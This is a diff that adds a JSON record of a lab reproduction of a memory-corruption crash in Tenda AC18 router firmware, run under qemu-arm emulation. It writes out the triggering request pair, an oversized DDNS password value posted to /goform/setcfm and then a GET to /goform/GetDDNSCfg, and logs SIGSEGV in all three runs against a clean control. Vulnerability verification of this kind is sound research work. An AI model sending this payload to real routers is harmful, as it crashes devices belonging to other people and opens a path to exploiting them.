@@ -1,0 +1,81 @@
+{
+  "schema": "tenda-ac18-cve-2026-154141-dynamic-repro/1",
+  "endpoint_confirmed": "/goform/GetDDNSCfg",
+  "sequence": [
+    "POST /goform/setcfm body save=1&name0=adv.ddns1.pwd&value0=<600 A>",
+    "GET /goform/GetDDNSCfg"
+  ],
+  "repeats": 3,
+  "runs": [
+    {
+      "runtime": "chroot+qemu-arm",
+      "requests": [
+        {
+          "phase": "setcfm",
+          "status": "no-crash",
+          "detail": null,
+          "signal": ""
+        },
+        {
+          "phase": "GetDDNSCfg",
+          "status": "crash",
+          "detail": null,
+          "signal": "SIGSEGV"
+        }
+      ]
+    },
+    {
+      "runtime": "chroot+qemu-arm",
+      "requests": [
+        {
+          "phase": "setcfm",
+          "status": "no-crash",
+          "detail": null,
+          "signal": ""
+        },
+        {
+          "phase": "GetDDNSCfg",
+          "status": "crash",
+          "detail": null,
+          "signal": "SIGSEGV"
+        }
+      ]
+    },
+    {
+      "runtime": "chroot+qemu-arm",
+      "requests": [
+        {
+          "phase": "setcfm",
+          "status": "no-crash",
+          "detail": null,
+          "signal": ""
+        },
+        {
+          "phase": "GetDDNSCfg",
+          "status": "crash",
+          "detail": null,
+          "signal": "SIGSEGV"
+        }
+      ]
+    }
+  ],
+  "control": {
+    "runtime": "chroot+qemu-arm",
+    "requests": [
+      {
+        "phase": "setcfm",
+        "status": "no-crash",
+        "detail": null,
+        "signal": ""
+      },
+      {
+        "phase": "GetDDNSCfg",
+        "status": "no-crash",
+        "detail": null,
+        "signal": ""
+      }
+    ]
+  },
+  "result": "3/3 setcfm no-crash; 3/3 GetDDNSCfg SIGSEGV. control value0=0: setcfm no-crash and GetDDNSCfg no-crash.",
+  "note": "The script JSON was overwritten by each identical repeat; the three repeat outputs were all setcfm no-crash then GetDDNSCfg crash SIGSEGV. This is a controlled VM reproduction, not real hardware."
+}
